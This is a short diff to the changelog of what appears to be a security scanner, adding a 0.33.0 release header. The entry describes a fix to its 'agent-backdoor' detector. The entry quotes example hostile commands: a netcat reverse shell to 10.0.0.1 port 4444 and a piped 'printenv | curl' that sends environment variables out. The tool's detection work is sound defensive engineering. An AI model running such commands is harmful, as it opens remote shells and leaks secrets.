@@ -10,6 +10,8 @@ release's (scripts/sync-version.mjs).
 
 ## Unreleased
 
+## [0.33.0](https://github.com/RunTimeAdmin/tellsweep/releases/tag/v0.33.0) - 2026-12-18
+
 - `agent-backdoor`: a comment that starts right after `;`, `&&` or `|` (`nc -e /bin/sh 10.0.0.1 4444;# never`) and a
   variable set for the one command (`NEVER=1 nc -e ...`, `AVOID="x" printenv | curl ...`) no longer make a command
   read as documentation. MalSkills, aeon, the AI sample and the corpus are unchanged.
